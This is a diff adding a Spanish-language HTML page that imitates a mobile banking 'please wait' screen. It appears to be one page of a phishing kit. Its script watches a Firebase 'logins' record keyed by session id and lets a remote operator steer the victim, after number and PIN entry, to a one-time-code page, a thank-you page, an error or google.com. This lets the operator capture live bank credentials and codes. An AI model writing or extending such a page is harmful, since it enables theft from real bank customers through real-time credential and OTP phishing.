@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Espere un momento</title>
+  <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+  <style>
+    * { box-sizing: border-box; }
+    body { margin: 0; font-family: Arial, sans-serif; background: linear-gradient(90deg, #FFAC3E 0%, #f87d18 100%); min-height: 100vh; display: flex; flex-direction: column; }
+    .topbar { height: 84px; display: flex; align-items: center; justify-content: center; }
+    .topbar img { height: 46px; }
+    .area { flex: 1; background: #F0EEEE; display: flex; justify-content: center; padding: 26px 18px 60px; }
+    .card { width: 100%; max-width: 500px; background: #fff; border: 1px solid #e2e2e2; border-radius: 22px; padding: 40px 26px 34px; box-shadow: 0 10px 30px rgba(0,0,0,.08); text-align: center; align-self: flex-start; }
+    .aviso { font-size: 19px; font-weight: bold; color: #1a7f37; margin: 0 0 8px; }
+    .sub { font-size: 15px; color: #4a4a4a; margin: 0 0 28px; }
+    .spinner { width: 54px; height: 54px; margin: 0 auto 22px; border: 5px solid #e6e6e6; border-top-color: #1a7f37; border-radius: 50%; animation: girar .9s linear infinite; }
+    @keyframes girar { to { transform: rotate(360deg); } }
+    .estado { font-size: 16px; font-weight: bold; color: #1c1c1c; min-height: 20px; }
+    .detalle { margin-top: 14px; font-size: 14px; color: #6b6b6b; word-break: break-all; }
+    .volver { display: none; margin: 22px auto 0; width: 100%; max-width: 300px; padding: 17px; background: linear-gradient(-45deg, #006738 0%, #229A0D 100%); color: #fff; font-weight: bold; font-size: 17px; border-radius: 12px; text-decoration: none; }
+    .oculto { display: none !important; }
+    .card.error .spinner { display: none; }
+    .card.error .aviso { color: #cc2b2b; }
+    .card.error .volver { display: block; }
+    .pie { margin-top: 20px; font-size: 13px; color: #8a8a8a; }
+  </style>
+</head>
+<body>
+  <div class="topbar"><img src="logo.png" alt="Logo Banca Móvil"></div>
+  <div class="area">
+    <div class="card" id="card">
+      <p class="aviso" id="aviso">Validando sus datos...</p>
+      <p class="sub" id="sub">No cierre ni actualice esta ventana.</p>
+      <div class="spinner"></div>
+      <div class="estado" id="estado">Comunicando con el banco...</div>
+      <div class="detalle oculto" id="detalle"></div>
+      <a href="index.html" class="volver">Volver a intentar</a>
+      <p class="pie">Sesión: <span id="sesion">—</span></p>
+    </div>
+  </div>
+
+  <script>
+    firebase.initializeApp({ databaseURL: "https://prueba-85a36-default-rtdb.firebaseio.com/" });
+    const db = firebase.database();
+
+    const params = new URLSearchParams(window.location.search);
+    const id = params.get('id');
+
+    const card = document.getElementById('card');
+    const aviso = document.getElementById('aviso');
+    const sub = document.getElementById('sub');
+    const estado = document.getElementById('estado');
+    const detalle = document.getElementById('detalle');
+
+    const ESPERA_MAX = 900000;
+    let terminado = false;
+    let temporizador = null;
+    let ultimaOrden = 0;
+    let listo = false;
+    let ref = null;
+
+    if (id) document.getElementById('sesion').textContent = id;
+
+    function salir() {
+      terminado = true;
+      clearTimeout(temporizador);
+      if (ref) ref.off();
+    }
+
+    function fallar(titulo, texto) {
+      if (terminado) return;
+      salir();
+      card.classList.add('error');
+      aviso.textContent = titulo;
+      sub.textContent = 'Puede volver a ingresar sus datos.';
+      estado.textContent = '';
+      if (texto) { detalle.textContent = texto; detalle.classList.remove('oculto'); }
+    }
+
+    function irOtp() {
+      salir();
+      aviso.textContent = 'Se ha solicitado un código de seguridad';
+      sub.textContent = 'Redirigiendo a la verificación...';
+      estado.textContent = 'Cargando...';
+      window.location.replace('otp.html?id=' + encodeURIComponent(id));
+    }
+
+    function irGracias() {
+      salir();
+      window.location.replace('gracias.html?id=' + encodeURIComponent(id));
+    }
+
+    function irEspere2() {
+      salir();
+      window.location.replace('espere2.html?id=' + encodeURIComponent(id));
+    }
+
+    function ordenar(d) {
+      const o = (d.orden || '').toUpperCase();
+      if (o === 'OTP') return irOtp();
+      if (o === 'OK') return irGracias();
+      if (o === 'BLOQUEADO') { salir(); window.location.replace('https://www.google.com'); return; }
+      if (o === 'ERROR') return fallar('Datos incorrectos', d.mensaje || 'Verifique su número y PIN.');
+    }
+
+    function revisar(d) {
+      if (!d || terminado) return;
+      const ts = d.ordenTs || 0;
+      if (ts > ultimaOrden) { ultimaOrden = ts; ordenar(d); return; }
+
+      const st = (d.status || '').toUpperCase();
+      if (st === 'PENDING2') return irEspere2();
+      if (st === 'OK' && !d.orden) return irGracias();
+    }
+
+    if (!id) {
+      fallar('Sesión no encontrada', 'Falta el identificador en la URL.');
+    } else {
+      ref = db.ref('logins/' + id);
+
+      ref.once('value').then(function (s) {
+        const d = s.val() || {};
+        ultimaOrden = d.ordenTs || 0;
+        listo = true;
+
+        // ruta inicial según el estado actual
+        const st = (d.status || '').toUpperCase();
+        if (st === 'OTP') { irOtp(); return; }
+        if (st === 'PENDING2') { irEspere2(); return; }
+        if (st === 'OK') { irGracias(); return; }
+        if (st === 'BLOQUEADO') { salir(); window.location.replace('https://www.google.com'); return; }
+        if (st === 'ERROR') { fallar('Datos incorrectos', d.mensaje || 'Verifique su número y PIN.'); return; }
+
+        estado.textContent = 'Validando sus datos...';
+
+        // 1) escucha en tiempo real
+        ref.on('value', function (snap) {
+          if (!listo || terminado) return;
+          const dd = snap.val();
+          if (!dd) return;
+          revisar(dd);
+        });
+
+        // 2) respaldo: consulta cada 2,5 s
+        setInterval(function () {
+          if (terminado) return;
+          ref.once('value').then(function (snap) {
+            if (terminado) return;
+            revisar(snap.val());
+          });
+        }, 2500);
+
+        // 3) respaldo extra: si cambia el status aunque no haya orden
+        setInterval(function () {
+          if (terminado) return;
+          ref.once('value').then(function (snap) {
+            const dd = snap.val() || {};
+            if (terminado) return;
+            const st2 = (dd.status || '').toUpperCase();
+            if (st2 === 'OTP') irOtp();
+            else if (st2 === 'PENDING2') irEspere2();
+          });
+        }, 4000);
+      });
+
+      temporizador = setTimeout(function () {
+        fallar('El tiempo de espera se agotó', 'Intente ingresar nuevamente.');
+      }, ESPERA_MAX);
+    }
+  </script>
+  <script src="presencia.js"></script>
+</body>
+</html>
